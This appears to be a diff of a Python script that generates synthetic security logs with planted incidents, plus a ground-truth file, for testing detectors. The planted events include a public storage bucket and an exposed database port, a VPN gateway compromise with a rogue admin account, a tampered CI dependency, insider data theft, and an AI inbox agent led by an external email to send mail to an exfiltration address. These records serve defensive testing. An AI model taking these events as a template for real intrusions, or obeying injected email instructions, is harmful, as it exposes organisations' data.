+    b.add("cloud", at(10, 10), provider="aws", actor=actors[1], event_name="PutBucketPolicy",
+          resource=f"arn:aws:s3:::app-assets-{acct}", src_ip=CORP_IP,
+          params={"policy": {"Statement": [{"Effect": "Allow", "Principal": "*", "Action": "s3:GetObject",
+                                            "Condition": {"StringEquals": {"aws:PrincipalOrgID": "o-exampleorg"}}}]}})
+    b.add("cloud", at(12, 0), provider="azure", actor="ana.admin@example.com",
+          event_name="Microsoft.Storage/storageAccounts/write", resource="/subscriptions/0000/rg-app/stappdata",
+          src_ip=CORP_IP, params={"allowBlobPublicAccess": False})
+    # ---- PLANT: cloud misconfiguration (public bucket + Oracle listener open to the internet)
+    who = f"arn:aws:iam::{acct}:user/deploy-temp"
+    b.add("cloud", at(15, 40), plant="cloud_misconfiguration", provider="aws", actor=who,
+          event_name="DeleteBucketPublicAccessBlock", resource=f"arn:aws:s3:::finance-exports-{acct}", src_ip="198.51.100.77",
+          params={})
+    b.add("cloud", at(15, 41), plant="cloud_misconfiguration", provider="aws", actor=who, event_name="PutBucketPolicy",
+          resource=f"arn:aws:s3:::finance-exports-{acct}", src_ip="198.51.100.77",
+          params={"policy": {"Statement": [{"Effect": "Allow", "Principal": "*", "Action": "s3:GetObject"}]}})
+    b.add("cloud", at(15, 44), plant="cloud_misconfiguration", provider="aws", actor=who,
+          event_name="AuthorizeSecurityGroupIngress", resource="sg-0a1b2c3d4e5f60720 (oracle-db)",
+          src_ip="198.51.100.77", params={"ipProtocol": "tcp", "fromPort": 1521, "toPort": 1521, "cidrIp": "0.0.0.0/0"})
+
+
+def gen_edge(b: Builder) -> None:
+    r = b.rng
+    for _ in range(120):
+        b.add("edge", b.rand_time(6, 22), device="vpn-gw-01", event_type="vpn_session", user=r.choice(USERS),
+              src_ip=f"198.51.100.{r.randint(20, 49)}", result="success")
+    for _ in range(25):  # internet background noise: probes that go nowhere
+        b.add("edge", b.rand_time(0, 24), device="vpn-gw-01", event_type="ips_signature",
+              signature="Generic path traversal probe", severity="medium", action="blocked",
+              src_ip=f"192.0.2.{r.randint(200, 230)}")
+    b.add("edge", at(9, 28), device="vpn-gw-01", event_type="admin_login", actor="netadmin", src_ip="10.20.0.5",
+          result="success")
+    b.add("edge", at(9, 30), device="vpn-gw-01", event_type="config_change", actor="netadmin", src_ip="10.20.0.5",
+          change="updated split-tunnel routes", ticket="CHG-1042")
+    # ---- PLANT: edge-device exploitation (critical exploit signature, then admin account + config change)
+    b.add("edge", at(3, 12), plant="edge_exploitation", device="vpn-gw-01", event_type="ips_signature",
+          signature="CVE-2099-0417 auth bypass attempt (fake CVE)", severity="critical", action="detected",
+          src_ip="203.0.113.99")
+    b.add("edge", at(3, 15), plant="edge_exploitation", device="vpn-gw-01", event_type="admin_account_created",
+          actor="system", src_ip="203.0.113.99", new_account="svc-support")
+    b.add("edge", at(3, 16), plant="edge_exploitation", device="vpn-gw-01", event_type="config_change",
+          actor="svc-support", src_ip="203.0.113.99", change="allow SSH management from 203.0.113.99", ticket=None)
+    b.add("edge", at(3, 18), plant="edge_exploitation", device="vpn-gw-01", event_type="admin_login",
+          actor="svc-support", src_ip="203.0.113.99", result="success")
+
+
+# ------------------------------------------------------------------ CI, agents
+def _digest(s: str) -> str:
+    return "sha256:" + hashlib.sha256(s.encode()).hexdigest()[:16]
+
+
+def gen_ci(b: Builder) -> None:
+    pkgs = [("requests", "2.32.3"), ("fastjsonx", "3.2.0"), ("left-pad-utils", "1.0.4"), ("cryptography", "43.0.1"),
+            ("pyyaml", "6.0.2"), ("orjson", "3.10.7")]
+    builds = [("web-shop-build", 200 + i, at(8 + i, 15)) for i in range(9)]
+    builds += [("api-build", 205 + i, at(9 + 2 * i, 40)) for i in range(4)]
+    for pipeline, num, t in builds:
+        b.add("ci", t, pipeline=pipeline, build=num, step="checkout", status="ok")
+        for i, (name, ver) in enumerate(pkgs):
+            d = _digest(name + ver)
+            b.add("ci", t + timedelta(seconds=10 + i), pipeline=pipeline, build=num, step="dependency_verify",
+                  package=name, version=ver, lock_digest=d, fetched_digest=d, signature="valid",
+                  provenance_builder="https://ci.example.com/hosted-runner")
+        b.add("ci", t + timedelta(minutes=3), pipeline=pipeline, build=num, step="build", status="ok")
+    # ---- PLANT: supply-chain attack (same version number, different bytes, bad signature, unknown builder)
+    t = at(16, 45)
+    b.add("ci", t, pipeline="api-build", build=212, step="checkout", status="ok")
+    for i, (name, ver) in enumerate(pkgs):
+        d = _digest(name + ver)
+        bad = name == "fastjsonx"
+        b.add("ci", t + timedelta(seconds=10 + i), plant="supply_chain" if bad else None, pipeline="api-build",
+              build=212, step="dependency_verify", package=name, version=ver, lock_digest=d,
+              fetched_digest=_digest("tampered" + name) if bad else d, signature="invalid" if bad else "valid",
+              provenance_builder="unknown" if bad else "https://ci.example.com/hosted-runner")
+    b.add("ci", t + timedelta(minutes=3), pipeline="api-build", build=212, step="build", status="ok")
+
+
+def gen_agent(b: Builder) -> None:
+    r = b.rng
+    for i in range(20):
+        t = b.rand_time(8, 18)
+        trace = f"tr-{i:04d}"
+        agent, plan = r.choice([("inbox-assistant", ["search_mail", "summarize"]),
+                                ("ticket-triage", ["read_ticket", "lookup_user", "set_priority"])])
+        b.add("agent", t, trace_id=trace, agent=agent, event="plan", approved_plan=plan, user=r.choice(USERS))
+        b.add("agent", t + timedelta(seconds=2), trace_id=trace, agent=agent, event="read",
+              content_origin=r.choice(["internal", "external"]), source="mailbox" if agent == "inbox-assistant" else "itsm")
+        for k, tool in enumerate(plan):
+            b.add("agent", t + timedelta(seconds=4 + k), trace_id=trace, agent=agent, event="tool_call", tool=tool,
+                  destination=None, args_sha256=hashlib.sha256(f"{trace}{tool}".encode()).hexdigest()[:12])
+    # Tricky benign: off-plan tool call, but the trace only read internal content.
+    t = at(15, 5)
+    b.add("agent", t, trace_id="tr-0500", agent="ticket-triage", event="plan", approved_plan=["read_ticket"],
+          user="lena@example.com")
+    b.add("agent", t + timedelta(seconds=2), trace_id="tr-0500", agent="ticket-triage", event="read",
+          content_origin="internal", source="itsm")
+    b.add("agent", t + timedelta(seconds=3), trace_id="tr-0500", agent="ticket-triage", event="tool_call",
+          tool="lookup_user", destination=None, args_sha256="5d1c0e7a9b11")
+    # ---- PLANT: indirect prompt injection (external email steers the agent to an unapproved send)
+    t = at(13, 40)
+    b.add("agent", t, plant="indirect_prompt_injection", trace_id="tr-0999", agent="inbox-assistant", event="plan",
+          approved_plan=["search_mail", "summarize"], user="fatima@example.com")
+    b.add("agent", t + timedelta(seconds=2), plant="indirect_prompt_injection", trace_id="tr-0999",
+          agent="inbox-assistant", event="read", content_origin="external", source="mailbox",
+          sender_domain="vendor-invoices.example.org")
+    b.add("agent", t + timedelta(seconds=3), trace_id="tr-0999", agent="inbox-assistant", event="tool_call",
+          tool="search_mail", destination=None, args_sha256="aa01bb02cc03")
+    b.add("agent", t + timedelta(seconds=5), plant="indirect_prompt_injection", trace_id="tr-0999",
+          agent="inbox-assistant", event="tool_call", tool="send_email", destination="drop@exfil-mail.example",
+          args_sha256="9f8e7d6c5b4a")
+
+
+# ------------------------------------------------------------------ data security
+def gen_dlp(b: Builder) -> None:
+    r = b.rng
+    people = ["ben", "chen", "hana", "olga", "ravi", "rosa", "sam", "uma", "wen", "zane"]
+    MB = 1024 * 1024
+    for d in range(-14, 1):
+        for name in people:
+            for _ in range(r.randint(0, 3)):
+                ext = r.random() < 0.2
+                b.add("dlp", at(r.randint(8, 17), r.randint(0, 59), day=d), user=f"{name}@example.com",
+                      action="email_attachment" if ext else "upload",
+                      destination="partner.example.org" if ext else "sharepoint.example.com",
+                      destination_type="email_external" if ext else "corporate",
+                      bytes=r.randint(1, 40) * MB, records=r.randint(0, 500), label=r.choice(["general", "internal"]))
+    # Tricky benign: a large video to the CORPORATE site.
+    b.add("dlp", at(13, 0), user="hana@example.com", action="upload", destination="sharepoint.example.com",
+          destination_type="corporate", bytes=1500 * MB, records=0, label="general")
+    # ---- PLANT: data exfiltration (bulk CRM export to personal cloud storage)
+    for k in range(6):
+        b.add("dlp", at(18, 30 + 3 * k), plant="data_exfiltration", user="olga@example.com", action="upload",
+              destination="drive.personal-storage.example", destination_type="personal_cloud", bytes=540 * MB,
+              records=8000, label="confidential")
+    # ---- PLANT (insider, DLP half): the DBA copies to USB right after the night-time pull
+    b.add("dlp", at(2, 40), plant="insider_threat", user="ravi@example.com", action="copy",
+          destination="USB: SanDisk (removable)", destination_type="usb", bytes=2100 * MB, records=1200000,
+          label="confidential")
+
+
+def gen_db(b: Builder) -> None:
+    r = b.rng
+    for d in range(-14, 1):
+        for _ in range(6):  # ravi: daytime DBA work
+            b.add("db", at(r.randint(8, 18), r.randint(0, 59), day=d), db="ORCLPDB1", db_user="DBA_RAVI",
+                  os_user="ravi", client_host="WS-029", program="sqlplus", action="SELECT",
+                  object=r.choice(["SYS.DBA_SEGMENTS", "HR.EMPLOYEES", "APP.ORDERS"]), rows=r.randint(10, 5000))
+        for _ in range(4):  # meera: daytime + the nightly export job she owns
+            b.add("db", at(r.randint(9, 17), r.randint(0, 59), day=d), db="ORCLPDB1", db_user="DBA_MEERA",
+                  os_user="meera", client_host="WS-030", program="SQL Developer", action="SELECT",
+                  object="APP.ORDERS", rows=r.randint(10, 3000))
+        b.add("db", at(1, 0, day=d), db="ORCLPDB1", db_user="DBA_MEERA", os_user="oracle", client_host="SRV-SQL01",
+              program="expdp", action="EXPORT", object="SCHEMA:APP", rows=900000)
+        for _ in range(10):  # the shop application, around the clock
+            b.add("db", at(r.randint(0, 23), r.randint(0, 59), day=d), db="ORCLPDB1", db_user="APP_SHOP",
+                  os_user="tomcat", client_host="SRV-APP02", program="JDBC Thin Client", action="SELECT",
+                  object="APP.PRODUCTS", rows=r.randint(1, 50))
+    # Tricky benign: ravi's large but daytime query (month-end report).
+    b.add("db", at(11, 0), db="ORCLPDB1", db_user="DBA_RAVI", os_user="ravi", client_host="WS-029", program="sqlplus",
+          action="SELECT", object="APP.ORDERS", rows=150000)
+    # ---- PLANT: insider threat (DBA bulk read + Data Pump export of HR/CUSTOMER at 02:00)
+    b.add("db", at(2, 13), plant="insider_threat", db="ORCLPDB1", db_user="DBA_RAVI", os_user="ravi",
+          client_host="WS-029", program="sqlplus", action="SELECT", object="HR.EMPLOYEES", rows=250000)
+    b.add("db", at(2, 25), plant="insider_threat", db="ORCLPDB1", db_user="DBA_RAVI", os_user="ravi",
+          client_host="WS-029", program="expdp", action="EXPORT", object="SCHEMA:CUSTOMER", rows=1200000)
+
+
+def build() -> tuple[dict[str, list[dict]], dict[str, dict]]:
+    b = Builder()
+    for gen in (gen_idp, gen_helpdesk, gen_email, gen_edr, gen_dns, gen_netflow, gen_waf, gen_api, gen_cloud,
+                gen_edge, gen_ci, gen_agent, gen_dlp, gen_db):
+        gen(b)
+    return b.finish()
+
+
+def render() -> dict[str, str]:
+    """File name -> file text, exactly as written to fixtures/."""
+    datasets, truth = build()
+    files = {SOURCES[src][0]: "".join(json.dumps(ev, sort_keys=False) + "\n" for ev in evs)
+             for src, evs in datasets.items()}
+    files["ground_truth.json"] = json.dumps(truth, indent=1) + "\n"
+    return files
+
+
+def main() -> None:
+    FIXTURES.mkdir(exist_ok=True)
+    for name, text in render().items():
+        (FIXTURES / name).write_text(text, encoding="utf-8", newline="\n")
+    datasets, truth = build()
+    total = sum(len(v) for v in datasets.values())
+    print(f"wrote {len(datasets)} log sources, {total} events, {len(truth)} planted scenarios -> {FIXTURES}")
+
+
+if __name__ == "__main__":
+    main()
